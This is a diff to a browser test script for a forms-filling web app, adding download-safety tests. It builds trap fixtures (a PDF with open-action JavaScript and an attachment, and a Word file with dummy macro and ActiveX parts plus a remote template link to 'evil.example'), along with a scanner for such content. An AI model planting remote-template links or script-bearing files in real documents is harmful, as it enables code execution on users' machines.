@@ -24,6 +24,67 @@ def serve():
     threading.Thread(target=srv.serve_forever, daemon=True).start()
     return srv
 
+def make_trapped_pdf(src, dst):
+    """A fillable PDF carrying an open-action script, a document script and a hidden attachment."""
+    from pypdf import PdfWriter
+    from pypdf.generic import ArrayObject, DictionaryObject, NameObject, TextStringObject
+    w = PdfWriter(clone_from=src)
+    w.add_attachment("hidden.txt", b"hidden payload")
+    js = w._add_object(DictionaryObject({NameObject("/S"): NameObject("/JavaScript"), NameObject("/JS"): TextStringObject("app.alert('trap');")}))
+    names = w._root_object.setdefault(NameObject("/Names"), DictionaryObject())
+    names = names.get_object()
+    names[NameObject("/JavaScript")] = DictionaryObject({NameObject("/Names"): ArrayObject([TextStringObject("trap"), js])})
+    w._root_object[NameObject("/OpenAction")] = DictionaryObject({NameObject("/S"): NameObject("/JavaScript"), NameObject("/JS"): TextStringObject("app.alert('open');")})
+    with open(dst, "wb") as f: w.write(f)
+
+def pdf_active_content(path):
+    """Every script, launch or attachment object left anywhere in a PDF, reachable or not."""
+    from pypdf.generic import IndirectObject, DictionaryObject, StreamObject
+    r = PdfReader(path); found = []
+    ids = [(i, g) for g, objs in r.xref.items() for i in objs] + [(i, 0) for i in r.xref_objStm]
+    for i, g in ids:
+        try: o = r.get_object(IndirectObject(i, g, r))
+        except Exception: continue
+        d = o if isinstance(o, DictionaryObject) else None
+        if d is None: continue
+        if d.get("/S") in ("/JavaScript", "/Launch", "/SubmitForm", "/ImportData") or d.get("/Type") == "/EmbeddedFile" or "/EF" in d or "/JavaScript" in d or "/EmbeddedFiles" in d:
+            found.append("%d %s" % (i, d.get("/S") or d.get("/Type") or list(d.keys())))
+    return found
+
+def make_trapped_docx(src, dst):
+    """A Word template with a macro project, an ActiveX part and a link to an outside template."""
+    with zipfile.ZipFile(src) as zi, zipfile.ZipFile(dst, "w", zipfile.ZIP_DEFLATED) as zo:
+        for n in zi.namelist():
+            data = zi.read(n)
+            if n == "[Content_Types].xml":
+                data = data.decode().replace("wordprocessingml.document.main+xml", "ms-word.document.macroEnabled.main+xml").replace(
+                    "</Types>", '<Override PartName="/word/vbaProject.bin" ContentType="application/vnd.ms-office.vbaProject"/></Types>').encode()
+            if n == "word/_rels/document.xml.rels":
+                data = data.decode().replace("</Relationships>",
+                    '<Relationship Id="rIdVba" Type="http://schemas.microsoft.com/office/2006/relationships/vbaProject" Target="vbaProject.bin"/>'
+                    '<Relationship Id="rIdTpl" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="http://evil.example/t.dotm" TargetMode="External"/>'
+                    "</Relationships>").encode()
+            zo.writestr(n, data)
+        zo.writestr("word/vbaProject.bin", b"not really a macro")
+        zo.writestr("word/activeX/activeX1.bin", b"not really a control")
+
+def check_hashes():
+    """asset-hashes.js must match the bundled files."""
+    sys.path.insert(0, os.path.join(ROOT, "tests"))
+    import update_hashes
+    return open(os.path.join(ROOT, "asset-hashes.js")).read() == update_hashes.render()
+
+async def wait_js(pg, expr, timeout=30000):
+    """Poll a page expression. Playwright's wait_for_function uses eval, which the site's CSP blocks."""
+    from playwright.async_api import TimeoutError as PWTimeout
+    end = asyncio.get_event_loop().time() + timeout / 1000
+    while True:
+        if await pg.evaluate("() => !!(" + expr + ")"):
+            return
+        if asyncio.get_event_loop().time() > end:
+            raise PWTimeout("Timed out waiting for: " + expr)
+        await asyncio.sleep(0.1)
+
 async def save(pg, sel, out, name):
     async with pg.expect_download() as d:
         await pg.click(sel)
@@ -56,6 +117,7 @@ async def run(browser, out, label):
     pg = await ctx.new_page()
     errors = []
     pg.on("pageerror", lambda e: errors.append(str(e)))
+    pg.on("console", lambda m: errors.append("CSP: " + m.text) if "Content Security Policy" in m.text else None)
     await pg.goto(URL)
     await pg.evaluate("localStorage.clear()"); await pg.reload()
 
@@ -104,7 +166,7 @@ async def run(browser, out, label):
 
     # Form 99 (both copies)
     await pg.click("#formChoices .choice >> nth=1")
-    await pg.wait_for_function("document.querySelector('#fillStatus').textContent.startsWith('AFCW IMT 99')")
+    await wait_js(pg, "document.querySelector('#fillStatus').textContent.startsWith('AFCW IMT 99')")
     await pg.fill("#fillFields input >> nth=0", "Test, Cadet A")
     p = await save(pg, "#fillDownload", out, "f99.pdf")
     n = sum(1 for v in PdfReader(p).get_fields().values() if v.get("/V") == "Test, Cadet A")
@@ -121,14 +183,14 @@ async def run(browser, out, label):
 
     # Form 10, Report of Conduct
     await pg.click("#formChoices .choice:has-text('Form 10')")
-    await pg.wait_for_function("document.querySelector('#fillStatus').textContent.startsWith('AFCW IMT 10')")
+    await wait_js(pg, "document.querySelector('#fillStatus').textContent.startsWith('AFCW IMT 10')")
     await pg.wait_for_selector(".fp-page canvas")
     await pg.get_by_label("1. Cadet name (Last, First, MI)").focus()
-    await pg.wait_for_function("document.querySelectorAll('.fp-box.on').length === 1")
+    await wait_js(pg, "document.querySelectorAll('.fp-box.on').length === 1")
     await pg.get_by_label("1. Cadet name (Last, First, MI)").fill("Morgan, Taylor R")
     shown = await pg.inner_text(".fp-box.on")
     PAINT = "(() => { const c = document.querySelector('.fp-page canvas'); if (!c || !c.width) return 0; const d = c.getContext('2d').getImageData(0, 0, c.width, c.height).data; let dark = 0; for (let i = 0; i < d.length; i += 400) if (d[i] < 128) dark++; return dark; })()"
-    try: await pg.wait_for_function(PAINT + " > 50", timeout=15000)
+    try: await wait_js(pg, PAINT + " > 50", timeout=15000)
     except Exception: pass
     painted = await pg.evaluate(PAINT)
     check(shown == "Morgan, Taylor R" and painted > 50, "form preview draws Form 10, outlines the blank and shows the answer")
@@ -149,7 +211,7 @@ async def run(browser, out, label):
     await pg.click("#formChoices .choice:has-text('Feedback worksheet')")
     href = await pg.get_attribute("#libraryFiles a", "href")
     check(href and (await pg.request.get(URL + href)).ok, "Classification Directory link opens")
-    await pg.wait_for_function("document.querySelector('#fillStatus').textContent.startsWith('CW Form 724')")
+    await wait_js(pg, "document.querySelector('#fillStatus').textContent.startsWith('CW Form 724')")
     await pg.get_by_label("Name (Last, First MI)").fill("Diaz, Casey M")
     await pg.get_by_label("Type of assessment").select_option("Mid-term")
     await pg.get_by_label("1. Duty performance").select_option("Exceeded expectations")
@@ -162,7 +224,7 @@ async def run(browser, out, label):
 
     # AF Form 174, general counseling
     await pg.click("#formChoices .choice:has-text('AF Form 174')")
-    await pg.wait_for_function("document.querySelector('#fillStatus').textContent.startsWith('AF Form 174')")
+    await wait_js(pg, "document.querySelector('#fillStatus').textContent.startsWith('AF Form 174')")
     await pg.get_by_label("9. Summary of counseling").fill("On 23 November 2026 we discussed formation standards.")
     p = await save(pg, "#fillDownload", out, "f174.pdf")
     v = PdfReader(p).get_fields()["9SUMMARYOFCOUNSELING Give details facts specific dates times names sequence of events etc"].get("/V")
@@ -170,7 +232,7 @@ async def run(browser, out, label):
 
     # AFCW IMT 311, bed rest or post duty rest
     await pg.click("#formChoices .choice:has-text('AFCW IMT 311')")
-    await pg.wait_for_function("document.querySelector('#fillStatus').textContent.startsWith('AFCW IMT 311')")
+    await wait_js(pg, "document.querySelector('#fillStatus').textContent.startsWith('AFCW IMT 311')")
     await pg.locator("#fillFields").get_by_label("Cadet name (Last, First)").fill("Morgan, Taylor")
     await pg.locator("#fillFields").get_by_label("Lunch").check()
     p = await save(pg, "#fillDownload", out, "f311.pdf")
@@ -188,22 +250,52 @@ async def run(browser, out, label):
     # Uploaded fillable PDF and Word template
     await pg.click("#formChoices .choice:has-text('Your own template')")
     await pg.set_input_files("#fillFile", os.path.join(FIX, "blank_form.pdf"))
-    await pg.wait_for_function("document.querySelector('#fillStatus').textContent.startsWith('blank_form')")
+    await wait_js(pg, "document.querySelector('#fillStatus').textContent.startsWith('blank_form')")
     await pg.fill("#ff0", "Upload, Test")
     p = await save(pg, "#fillDownload", out, "upload.pdf")
     check(PdfReader(p).get_fields()["CadetName"].get("/V") == "Upload, Test", "uploaded PDF fills")
     await pg.set_input_files("#fillFile", os.path.join(FIX, "template.docx"))
-    await pg.wait_for_function("document.querySelector('#fillStatus').textContent.startsWith('template')")
+    await wait_js(pg, "document.querySelector('#fillStatus').textContent.startsWith('template')")
     await pg.fill("#ff0", "CS-11/CC")
     p = await save(pg, "#fillDownload", out, "template.docx")
     with zipfile.ZipFile(p) as z:
         check("CS-11/CC" in z.read("word/document.xml").decode(), "Word template fills")
 
+    # Download safety: uploaded files come back without scripts, attachments or macros
+    trap = os.path.join(out, "trap_form.pdf")
+    make_trapped_pdf(os.path.join(FIX, "blank_form.pdf"), trap)
+    await pg.set_input_files("#fillFile", trap)
+    await wait_js(pg, "document.querySelector('#fillStatus').textContent.startsWith('trap_form')")
+    await pg.fill("#ff0", "Safe, Test")
+    p = await save(pg, "#fillDownload", out, "trap.pdf")
+    found = pdf_active_content(p)
+    check(not found and PdfReader(p).get_fields()["CadetName"].get("/V") == "Safe, Test",
+          "uploaded PDF downloads without scripts or attachments" + (" (found %s)" % found if found else ""))
+    trapdoc = os.path.join(out, "trap_template.docx")
+    make_trapped_docx(os.path.join(FIX, "template.docx"), trapdoc)
+    await pg.set_input_files("#fillFile", trapdoc)
+    await wait_js(pg, "document.querySelector('#fillStatus').textContent.startsWith('trap_template')")
+    await pg.fill("#ff0", "CS-11/CC")
+    p = await save(pg, "#fillDownload", out, "trap.docx")
+    with zipfile.ZipFile(p) as z:
+        names = z.namelist(); rels = "".join(z.read(n).decode() for n in names if n.endswith(".rels"))
+        ok = not any("vbaProject" in n or "activeX" in n for n in names) and "evil.example" not in rels and "macroEnabled" not in z.read("[Content_Types].xml").decode()
+    check(ok and "CS-11/CC" in zipfile.ZipFile(p).read("word/document.xml").decode(), "uploaded Word file downloads without macros or outside links")
+    # A bundled form that does not match its fingerprint is refused
+    async def tampered(route):
+        r = await route.fetch(); body = await r.body()
+        await route.fulfill(response=r, body=body + b"%tampered")
+    await pg.route("**/afcw-imt-311.pdf", tampered)
+    await pg.click("#formChoices .choice:has-text('311')")
+    await wait_js(pg, "/integrity check/.test(document.querySelector('#fillStatus').textContent)")
+    check(True, "a tampered built-in form is refused")
+    await pg.unroute("**/afcw-imt-311.pdf")
+
     # Paperwork checker: the site's own examples pass, a flawed memorandum is caught
     await pg.click(".doc-tab[data-doc=check]")
     for name in ("memo.docx", "character.docx"):
         await pg.set_input_files("#checkFile", os.path.join(out, name))
-        await pg.wait_for_function("document.querySelector('#checkSummary').textContent.startsWith(%r)" % name)
+        await wait_js(pg, "document.querySelector('#checkSummary').textContent.startsWith(%r)" % name)
         summary = await pg.inner_text("#checkSummary")
         check(" 0 corrections" in summary or "no problems" in summary, "checker finds no corrections in " + name + " (" + summary + ")")
     bad = make_docx(os.path.join(out, "flawed.docx"), [
@@ -211,7 +303,7 @@ async def run(browser, out, label):
         "I can't attend the memo brief in order to study for [Subject].", "The form was submitted late by the cadet.",
         "taylor r. morgan, C1C, USAFA", "Cadet, CS-11", "Attachments:", "1. One", "2. Two"])
     await pg.set_input_files("#checkFile", bad)
-    await pg.wait_for_function("document.querySelector('#checkSummary').textContent.startsWith('flawed')")
+    await wait_js(pg, "document.querySelector('#checkSummary').textContent.startsWith('flawed')")
     txt = await pg.inner_text("#checkList")
     want = ["MEMORANDUM FOR in full", "day, month and year", "title case", "contractions", "not \"memo", "placeholder",
             "plain words", "passive voice", "capital letters", "number of attachments", "Number the paragraphs"]
@@ -239,6 +331,8 @@ async def main():
     srv = serve()
     out = tempfile.mkdtemp()
     fails = []
+    if check_hashes(): print("  ok   asset-hashes.js matches the bundled files")
+    else: print("  FAIL asset-hashes.js is out of date: run python tests/update_hashes.py"); fails.append("asset hashes")
     async with async_playwright() as p:
         for name in ("chromium", "webkit"):
             print(name)
